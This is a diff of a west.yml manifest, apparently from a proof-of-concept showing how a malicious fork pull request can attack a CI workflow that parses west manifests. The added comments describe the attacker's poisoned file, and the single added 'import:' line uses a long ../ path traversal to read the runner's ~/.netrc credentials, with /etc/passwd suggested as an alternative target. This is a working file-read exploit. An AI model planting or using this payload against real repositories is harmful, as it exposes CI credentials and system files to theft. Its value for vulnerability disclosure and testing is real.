@@ -1,8 +1,14 @@
-# Base (trusted) manifest for the demo victim repo. Minimal but valid.
-# This is what the workflow checks out from the base branch; it parses cleanly.
-# The attacker's fork PR replaces it with pr-west.yml (the poisoned version).
+# The attacker's poisoned west.yml. In the fork PR, this REPLACES the repo's
+# west.yml -- the entire change is the single added `import:` line.
+#
+# The import path is relative to the checked-out manifest repo
+#   ($GITHUB_WORKSPACE/ncs/nrf on the runner). Path.resolve() clamps `..` at /,
+# so an over-shoot of ../ reaches an absolute path from any depth. Here it
+# targets the runner user's home ~/.netrc planted by the workflow.
+# Swap the tail for /etc/passwd, /etc/hostname, etc. to show arbitrary read.
 manifest:
   version: "0.13"
   self:
+    import: ../../../../../../../../../../../../../../../../../../../../home/runner/.netrc
     path: nrf
   projects: []
